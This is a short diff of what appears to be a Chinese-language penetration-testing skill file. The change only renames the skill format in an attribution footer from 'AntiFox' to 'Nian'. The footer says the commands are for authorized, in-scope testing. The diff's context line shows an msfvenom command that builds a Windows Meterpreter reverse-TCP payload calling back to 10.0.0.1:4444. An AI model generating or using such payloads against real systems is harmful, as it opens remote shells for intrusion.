@@ -240,4 +240,4 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f psh
 
 ---
 
-> 本技能整理自 CyberSecurity-Skills（https://github.com/ 相关仓库）中的对应条目，已改写为 AntiFox 技能格式。命令示例仅供在授权范围内使用；动手前先确认目标在当前任务的测试范围内。
+> 本技能整理自 CyberSecurity-Skills（https://github.com/ 相关仓库）中的对应条目，已改写为 Nian 技能格式。命令示例仅供在授权范围内使用；动手前先确认目标在当前任务的测试范围内。
